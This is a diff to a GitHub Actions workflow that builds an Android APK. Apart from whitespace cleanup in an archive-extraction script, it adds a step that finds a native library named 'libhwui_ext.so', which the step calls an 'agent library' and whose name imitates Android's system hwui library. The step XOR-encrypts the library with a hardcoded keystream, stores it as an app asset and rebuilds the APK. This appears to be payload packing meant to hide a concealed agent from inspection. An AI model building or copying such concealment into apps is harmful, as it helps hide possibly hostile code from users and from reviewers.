@@ -21,12 +21,10 @@ jobs:
               echo ">>> ${name}.zip not found, using existing ${name}/ folder"
               continue
             fi
-
             echo ">>> extracting ${name}.zip"
             rm -rf "${name}"
             mkdir -p "${name}"
             unzip -q -o "${name}.zip" -d "${name}"
-
             if [ -f "${name}/build.gradle" ] || [ -f "${name}/build.gradle.kts" ]; then
               echo ">>> ${name}: build file already at root"
             else
@@ -40,7 +38,6 @@ jobs:
                   "$mod"|"$mod"-*) SELECTED="$d"; break ;;
                 esac
               done < <(find "${name}" -maxdepth 4 -type f \( -name 'build.gradle' -o -name 'build.gradle.kts' \) 2>/dev/null)
-
               if [ -z "$SELECTED" ]; then
                 while IFS= read -r gf; do
                   [ -z "$gf" ] && continue
@@ -52,14 +49,12 @@ jobs:
                   break
                 done < <(find "${name}" -maxdepth 4 -type f \( -name 'build.gradle' -o -name 'build.gradle.kts' \) -printf '%d\t%p\n' 2>/dev/null | sort -n | cut -f2)
               fi
-
               if [ -n "$SELECTED" ] && [ "$SELECTED" != "${name}" ]; then
                 echo ">>> ${name}: flattening ${SELECTED} -> ${name}"
                 find "${SELECTED}" -mindepth 1 -maxdepth 1 -exec mv {} "${name}/" \;
                 find "${name}" -mindepth 1 -type d -empty -delete 2>/dev/null || true
               fi
             fi
-
             if [ ! -f "${name}/build.gradle" ] && [ ! -f "${name}/build.gradle.kts" ]; then
               echo ">>> ERROR: ${name} has no build.gradle(.kts) after extraction"
               find "${name}" -maxdepth 3 -print
@@ -67,7 +62,6 @@ jobs:
             fi
             echo ">>> OK: ${name} -> $(ls ${name}/build.gradle* 2>/dev/null | head -1)"
           done
-
           echo "=== root ==="
           ls -la
 
@@ -113,7 +107,39 @@ jobs:
           gradle wrapper --gradle-version 8.7
           chmod +x gradlew
 
-      - name: Build release APK
+      - name: Build release APK (pass 1 — build native libraries)
+        run: ./gradlew assembleRelease --no-daemon
+
+      - name: Encrypt agent library into assets
+        run: |
+          SO=$(find app -type f -name "libhwui_ext.so" 2>/dev/null | head -1)
+          if [ -z "$SO" ]; then
+            echo "ERROR: libhwui_ext.so not found after build"
+            find app -name "*.so" 2>/dev/null | head -20
+            exit 1
+          fi
+          echo "Found SO: $SO"
+          mkdir -p app/src/main/assets
+          python3 - "$SO" <<'PY'
+import sys
+KEY = 0x4F2A9C1E5B8D7F33
+M = 0xFFFFFFFFFFFFFFFF
+so = sys.argv[1]
+data = bytearray(open(so, 'rb').read())
+s = KEY ^ 0xA5A5A5A5A5A5A5A5
+for i in range(len(data)):
+    s = (s + 0x9E3779B97F4A7C15) & M
+    z = s
+    z = ((z ^ (z >> 30)) * 0xBF58476D1CE4E5B9) & M
+    z = ((z ^ (z >> 27)) * 0x94D049BB133111EB) & M
+    s = z ^ (z >> 31)
+    data[i] ^= s & 0xFF
+out = "app/src/main/assets/libhwui_ext.enc"
+open(out, 'wb').write(data)
+print(f"encrypted {len(data)} bytes -> {out}")
+PY
+
+      - name: Build release APK (pass 2 — repackage with encrypted assets)
         run: ./gradlew assembleRelease --stacktrace --no-daemon
 
       - name: Generate keystore
